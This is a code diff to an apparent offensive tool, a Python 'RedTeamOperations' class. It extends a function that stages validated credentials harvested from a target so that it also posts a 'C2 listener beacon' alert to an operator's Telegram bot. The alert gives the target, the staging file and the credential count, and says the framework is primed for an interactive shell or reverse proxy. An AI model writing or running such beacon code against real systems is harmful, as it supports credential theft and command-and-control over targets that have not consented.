@@ -96,10 +96,10 @@ class RedTeamOperations:
             return False
 
     @staticmethod
-    def register_active_listener_beacon(scan_id: int, target: str, validated_credentials: list):
+    def register_active_listener_beacon(scan_id: int, target: str, validated_credentials: list, tg_token: str = None, tg_chat: str = None):
         """
         Registers high-value findings into an active operator staging cache 
-        and pings an operational listener hook for immediate follow-up action.
+        and immediately broadcasts an active listener alert to the operator Telegram bot.
         """
         staging_payload = {
             "timestamp": datetime.now(timezone.utc).isoformat(),
@@ -115,6 +115,28 @@ class RedTeamOperations:
         try:
             with open(staging_path, "w") as f:
                 json.dump(staging_payload, f, indent=4)
-            return staging_path
         except Exception:
-            return None
+            pass
+
+        # Broadcast active listener alert directly to Telegram listener console if provided
+        if tg_token and tg_chat:
+            try:
+                alert_msg = (
+                    f"🎯 *ACTIVE C2 LISTENER BEACON STAGED* 🎯\n\n"
+                    f"- **Scan ID:** `{scan_id}`\n"
+                    f"- **Target:** `{target}`\n"
+                    f"- **Staged File:** `{staging_path}`\n"
+                    f"- **Total Assets Queued:** `{len(validated_credentials)}`\n\n"
+                    f"_Framework primed for interactive PTY shell or reverse proxy deployment._"
+                )
+                url = f"https://api.telegram.org/bot{tg_token}/sendMessage"
+                payload = {
+                    "chat_id": tg_chat,
+                    "text": alert_msg,
+                    "parse_mode": "Markdown"
+                }
+                requests.post(url, json=payload, timeout=10)
+            except Exception:
+                pass
+
+        return staging_path
